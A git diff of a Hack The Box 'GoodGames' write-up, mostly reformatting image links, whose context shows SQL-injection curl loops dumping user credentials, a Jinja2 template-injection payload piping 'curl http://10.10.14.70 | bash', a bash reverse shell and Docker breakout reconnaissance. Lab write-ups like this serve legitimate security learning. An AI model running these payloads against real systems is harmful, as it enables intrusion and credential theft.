@@ -40,19 +40,19 @@ Enumerating first table of information_schema
 Enumerating all tables found
 `for i in $(seq 1 100); do echo "[+] For number $i: $(curl -s -X POST http://goodgames.htb/login --data "email=test%40test' union select 1,2,3,table_name from information_schema.tables limit $i,1-- -&password=test" | grep "Welcome" | sed "s/^ *//" | awk 'NF{print $NF}' | awk '{print $1}' FS="<")"; done`
 
-[![[Pasted image 20240323140137.png]]](https://github.com/sboutlendj/HackTheBox/blob/main/Pasted%20image%2020240323140137.png)
+![](https://github.com/sboutlendj/HackTheBox/blob/main/Pasted%20image%2020240323140137.png)
 
 #### Enumerating only DB main's tables
 `for i in $(seq 0 100); do echo "[+] For number $i: $(curl -s -X POST http://goodgames.htb/login --data "email=test%40test' union select 1,2,3,table_name from information_schema.tables where table_schema=\"main\" limit $i,1-- -&password=test" | grep "Welcome" | sed "s/^ *//" | awk 'NF{print $NF}' | awk '{print $1}' FS="<")"; done`
 
 Here, `\` is used as an escape character in the context of a shell command. Its purpose is to ensure that the double quotes are interpreted as literal characters within the string being sent to the server, rather than being interpreted by the shell.
-[![[Pasted image 20240323140753.png]]](https://github.com/sboutlendj/HackTheBox/blob/main/Pasted%20image%2020240323140753.png)
+![](https://github.com/sboutlendj/HackTheBox/blob/main/Pasted%20image%2020240323140753.png)
 
 #### Enumerating columns of table user
 
 `for i in $(seq 0 100); do echo "[+] For number $i: $(curl -s -X POST http://goodgames.htb/login --data "email=test%40test' union select 1,2,3,column_name from information_schema.columns where table_schema=\"main\" and table_name=\"user\" limit $i,1-- -&password=test" | grep "Welcome" | sed "s/^ *//" | awk 'NF{print $NF}' | awk '{print $1}' FS="<")"; done`
 
-[![[Pasted image 20240323141103.png]]](https://github.com/sboutlendj/HackTheBox/blob/main/Pasted%20image%2020240323141103.png)
+![](https://github.com/sboutlendj/HackTheBox/blob/main/Pasted%20image%2020240323141103.png)
 
 #### Dumping columns information: name, id, passwd
 `for i in $(seq 0 100); do echo "[+] For number $i: $(curl -s -X POST http://goodgames.htb/login --data "email=test%40test' union select 1,2,3,group_concat(name,0x3a,email,0x3a,password) from user limit $i,1-- -&password=test" | grep "Welcome" | sed "s/^ *//" | awk 'NF{print $NF}' | awk '{print $1}' FS="<")"; done`
@@ -71,7 +71,7 @@ https://crackstation.net/
 To get access to this, we need to add it to /etc/hosts
 http://internal-administration.goodgames.htb/
 
-[![[Pasted image 20240323170836.png]]](https://github.com/sboutlendj/HackTheBox/blob/main/Pasted%20image%2020240323170836.png)
+![](https://github.com/sboutlendj/HackTheBox/blob/main/Pasted%20image%2020240323170836.png)
 Trying credentials found user: *admin* pass: *superadministrator*
 
 ## Server Side Template Injection
@@ -85,7 +85,7 @@ Injecting a RCI payload:
 [![[Pasted image 20240323172433.png]]](https://github.com/sboutlendj/HackTheBox/blob/main/Pasted%20image%2020240323172433.png)
 
 Injecting *hostname -I*, we found we are in a container:
-[![[Pasted image 20240323172544.png]]](https://github.com/sboutlendj/HackTheBox/blob/main/Pasted%20image%2020240323172544.png)
+![](https://github.com/sboutlendj/HackTheBox/blob/main/Pasted%20image%2020240323172544.png)
 
 ### Creating a reverse shell using bash
 
@@ -97,14 +97,14 @@ bash -i >& /dev/tcp/10.10.14.70/4443 0>&1
 payload:
 `{{ self._TemplateReference__context.cycler.__init__.__globals__.os.popen('curl http://10.10.14.70 | bash').read() }}`
 
-[![[Pasted image 20240323173448.png]]](https://github.com/sboutlendj/HackTheBox/blob/main/Pasted%20image%2020240323173448.png)
+![](https://github.com/sboutlendj/HackTheBox/blob/main/Pasted%20image%2020240323173448.png)
 
 Interactive shell
 
 ## Docker Breakout
 [[Docker Breakout]]
 
-[![[Pasted image 20240323192630.png]]](https://github.com/sboutlendj/HackTheBox/blob/main/Pasted%20image%2020240323192630.png)
+![](https://github.com/sboutlendj/HackTheBox/blob/main/Pasted%20image%2020240323192630.png)
 
 `1000`: This part represents the group ID (GID) of the file. Since a group name is not displayed, it's likely that there's no corresponding entry in the container's `/etc/group` file for this GID. In many Linux distributions, a GID of 1000 is commonly the first user created on the system (often not `root`), suggesting this file might have been created or brought into the container from the host system or another context where the GID 1000 has a specific group name.
 
@@ -114,7 +114,7 @@ Permission on files are showing users ids instead of names!
 
 `mount | grep home`
 
-[![[Pasted image 20240323193536.png]]](https://github.com/sboutlendj/HackTheBox/blob/main/Pasted%20image%2020240323193536.png)
+![](https://github.com/sboutlendj/HackTheBox/blob/main/Pasted%20image%2020240323193536.png)
 
 Reviewing open ports in the container:
 
@@ -138,10 +138,11 @@ Reviewing open ports in the container:
 To transfer this script, we can do it by encoding in base64
 
 `base64 -w 0 ports.sh | xclip -sel clip` 
+
 ![](https://github.com/sboutlendj/HackTheBox/blob/main/Pasted%20image%2020240323201108.png)
 
 Before we infered that the victine is 172.19.0.1 because is the only IP found as it's the gateway
-[![[Pasted image 20240323201152.png]]](https://github.com/sboutlendj/HackTheBox/blob/main/Pasted%20image%2020240323201152.png)
+![](https://github.com/sboutlendj/HackTheBox/blob/main/Pasted%20image%2020240323201152.png)
 
 Trying by SSH since port 22 is open using user *augustus* and the password we already found before *superadministrator*
 
